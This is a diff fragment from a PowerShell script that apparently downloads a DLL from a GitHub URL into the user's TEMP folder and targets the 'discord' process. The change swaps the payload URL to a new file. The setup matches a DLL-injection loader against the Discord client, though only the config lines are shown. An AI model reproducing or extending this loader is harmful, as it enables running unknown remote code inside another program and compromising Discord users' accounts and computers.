@@ -6,7 +6,7 @@
 $ErrorActionPreference = "Stop"
 
 # --- Config ---
-$DllUrl   = "https://raw.githubusercontent.com/nulltech592/smile.dll/main/smile.dll"
+$DllUrl   = "https://github.com/nulltech592/JADUU/blob/main/co__.dll"
 $DllPath  = "$env:TEMP\smile.dll"
 $ProcName = "discord"
 
